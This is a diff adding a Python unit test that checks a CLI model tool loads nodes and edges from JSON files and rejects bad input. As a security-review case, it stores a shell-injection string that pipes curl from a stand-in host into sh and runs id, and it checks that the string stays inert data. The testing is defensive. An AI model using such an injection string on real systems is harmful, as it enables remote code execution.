@@ -133,6 +133,27 @@ class Model(unittest.TestCase):
                                               "where": "seen with token=abc123"}))
         self.assertNotIn("abc123", json.dumps(self.nodes()))
 
+    def test_a_node_and_an_edge_can_come_from_a_file(self):                      # security review M6
+        node = self.root / "node.json"
+        hostile = "seen on '; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"
+        node.write_text(json.dumps({"kind": "page", "surface": "web", "path": "/a", "source": "dynamic", "where": hostile}))
+        r = self.cli("add", "--node-file", str(node))
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertIn("curl http://evil.example.test/p", json.dumps(self.nodes()))
+        node.write_text(json.dumps({"kind": "page", "surface": "web", "path": "/b"}))
+        self.assertEqual(self.cli("add", "--node-file", str(node)).returncode, 0)
+        edge = self.root / "edge.json"
+        edge.write_text(json.dumps({"from": "web:/b", "to": "web:/b", "kind": "links"}))
+        self.assertEqual(self.cli("add", "--edge-file", str(edge)).returncode, 0)
+        self.assertEqual(len(app_model.load(self.root)["edges"]), 1)
+        for args in (("--node-file", str(self.root / "missing.json")), ("--node-file", str(edge), "--edge-file", str(edge)),
+                     ("--node-file", str(node), "--node", "{}")):
+            self.assertEqual(self.cli("add", *args).returncode, 2, args)
+        node.write_text("[1]")
+        self.assertEqual(self.cli("add", "--node-file", str(node)).returncode, 2)
+        node.write_text("x" * (app_model.MAX_ARGUMENT + 1))
+        self.assertEqual(self.cli("add", "--node-file", str(node)).returncode, 2)
+
     def test_edges_join_existing_nodes_and_are_deduplicated(self):
         for path in ("/a", "/b"):
             self.cli("add", "--node", json.dumps({"kind": "page", "surface": "web", "path": path}))
